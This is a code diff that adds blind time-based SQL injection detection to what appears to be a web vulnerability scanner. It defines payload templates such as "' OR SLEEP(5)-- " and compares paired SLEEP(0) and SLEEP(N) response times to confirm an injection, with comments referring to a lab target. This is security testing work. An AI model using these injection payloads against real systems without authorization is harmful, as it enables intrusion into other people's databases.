@@ -153,3 +153,99 @@ def generate_boolean_pairs(
         if len(result) >= max(1, min(int(limit), 8)):
             break
     return result
+
+# --- Blind timing: the last channel when the query's result never reaches the page ---
+#
+# A boolean oracle needs the response to differ. Some applications run the statement and then
+# discard what it returned: one lab interpolates `name` into a prepared statement, executes it,
+# fetches the rows into a variable and renders a fixed "Contact sent successfully" page. Nothing
+# about the result is observable, so no content comparison can reach it, and delay is all that
+# is left.
+#
+# This mirrors the paired-duration test already proven for command injection. The pair is what
+# makes it evidence: both arms carry the same injection and the same text, differing only in the
+# number of seconds, so the application's own latency cancels instead of having to be modelled,
+# and a value that is merely stored cannot tell the two durations apart.
+_SQL_SLEEP_SECONDS = 5
+_SQL_DELAY_FRACTION = 0.6
+#: `OR`, not `AND`: the lab's statement ANDs four bound placeholders before the injected field,
+#: and a false conjunct lets the engine skip the sleep entirely. `OR` forces evaluation.
+#: Two forms only - a quoted string context and a bare numeric one - because each costs a
+#: request at every point that reaches this stage.
+_SQL_TIMING_FORMS: tuple[tuple[str, str], ...] = (
+    ("single_quote_or", "{base}' OR SLEEP({sec})-- "),
+    ("numeric_or", "{base} OR SLEEP({sec})-- "),
+)
+
+
+def sql_timing_forms() -> tuple[str, ...]:
+    return tuple(name for name, _ in _SQL_TIMING_FORMS)
+
+
+def sql_timing_payload(baseline_value: str, form: str, seconds: int) -> str:
+    """One form at one duration; ``seconds=0`` is the paired control."""
+    template = dict(_SQL_TIMING_FORMS)[form]
+    return template.format(base=baseline_value or "1", sec=seconds)
+
+
+def sql_sleep_seconds() -> int:
+    return _SQL_SLEEP_SECONDS
+
+
+def sql_delay_is_interesting(elapsed: float, reference: float) -> bool:
+    """Worth spending the confirming arms on: about the requested sleep longer than baseline."""
+    return elapsed - reference >= _SQL_SLEEP_SECONDS * _SQL_DELAY_FRACTION
+
+
+def sql_blind_timing_signal(
+    *,
+    form: str,
+    fast: tuple[float, float],
+    slow: tuple[float, float],
+    baseline: float,
+) -> dict[str, Any] | None:
+    """Score the paired-duration SQL test. ``None`` unless both arms hold.
+
+    ``fast`` and ``slow`` are two measurements each of ``SLEEP(0)`` and ``SLEEP(N)`` through the
+    same form. Two of each keeps one slow response from confirming.
+
+    Command injection's third guard - the same text without the separator - has no analogue
+    here. There, the separator is what turns text into a command, so dropping it isolates the
+    vector. Here the two arms are already byte-identical but for the digit, so the fast arm *is*
+    that control: an endpoint slow for the shape rather than the duration fails guard two.
+    """
+    threshold = _SQL_SLEEP_SECONDS * _SQL_DELAY_FRACTION
+    slowest_fast = max(fast)
+    fastest_slow = min(slow)
+    if fastest_slow - slowest_fast < threshold:
+        return None
+    if slowest_fast - baseline >= threshold:
+        # The SLEEP(0) arm is itself delayed, so the delay does not come from the duration.
+        return None
+    return {
+        "vuln_class": "SQLi",
+        "status": "confirmed",
+        "confidence": 0.85,
+        "rationale": (
+            f"The value reaches the SQL engine: in a {form} context, `SLEEP("
+            f"{_SQL_SLEEP_SECONDS})` delayed the response by "
+            f"{fastest_slow - slowest_fast:.1f}s over the identical request carrying `SLEEP(0)` "
+            f"({slowest_fast:.1f}s), twice. This endpoint never returns anything derived from "
+            "the query, so delay is the only channel, and a value that were merely stored "
+            "could not distinguish the two durations."
+        ),
+        "signals": [
+            f"sql_timing_form:{form}",
+            f"sleep_seconds:{_SQL_SLEEP_SECONDS}",
+            f"delay_sec:{fastest_slow - slowest_fast:.1f}",
+        ],
+        "source": "sql_blind_timing",
+        "proof": {
+            "stage": "sql_blind_timing",
+            "form": form,
+            "sleep_seconds": _SQL_SLEEP_SECONDS,
+            "baseline_sec": round(baseline, 2),
+            "sleep_zero_sec": [round(v, 2) for v in fast],
+            "sleep_n_sec": [round(v, 2) for v in slow],
+        },
+    }
